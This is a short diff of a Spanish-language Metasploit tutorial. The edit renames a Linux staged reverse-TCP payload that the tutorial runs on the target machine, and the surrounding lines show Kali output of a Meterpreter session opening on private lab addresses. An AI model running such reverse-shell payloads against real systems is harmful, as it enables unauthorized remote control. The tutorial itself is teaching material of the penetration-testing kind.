@@ -24,9 +24,10 @@ Ponemos a escuchar metasploit:
 
 Lo ejecutamos en la maquina remota y veremos aparecer la nueva sesión:
 
-	$ ./tcp5555.elf
+	$ ./linux-shell-staged-reverse-tcp-5555.elf
 
 Kali:
+
 	[*] Sending stage (861348 bytes) to 172.31.255.115
 	[*] Meterpreter session 2 opened (172.31.255.129:5555 -> 172.31.255.115:42798) at 2019-04-08 22:12:57 +0200
 
